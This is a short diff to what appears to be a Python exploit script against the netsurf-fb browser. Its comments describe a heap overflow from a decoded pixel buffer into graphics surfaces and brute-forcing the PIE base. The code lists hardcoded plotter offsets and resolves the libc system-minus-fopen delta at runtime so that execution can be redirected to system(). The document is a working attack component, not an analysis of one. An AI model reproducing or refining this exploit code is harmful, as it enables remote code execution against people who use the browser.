@@ -3,7 +3,8 @@
 #
 # The exploit sweeps a sparse write upward from the decoded pixel buffer into the
 # graphics surfaces allocated after it. One attempt generates a payload for one
-# PIE base candidate and loads it in a fresh netsurf-fb process.
+# PIE base candidate and loads it in a fresh netsurf-fb process. The libc
+# system - fopen delta is resolved from the target libc at startup.
 
 import ctypes
 import http.server
@@ -36,8 +37,8 @@ PLOTTERS = [0x264f80, 0x2654e0, 0x268560, 0x264fa0, 0x268870, 0x264f50,
             0x2689b0, 0x265b60, 0x268a70, 0x268440, 0x2687b0, 0x266060,
             0x266520, 0x2662c0, 0x265e90]
 
-# libc symbol offsets move with every point release; take the system - fopen
-# delta from the libc the browser loads instead of pinning it.
+# libc symbol offsets change across point releases, so read the delta from the
+# libc the browser loads instead of pinning it.
 _LIBC = ctypes.CDLL("/lib/i386-linux-gnu/libc.so.6")
 SYSTEM_FOPEN_DELTA = (ctypes.cast(_LIBC.system, ctypes.c_void_p).value -
                       ctypes.cast(_LIBC.fopen, ctypes.c_void_p).value) & 0xffffffff
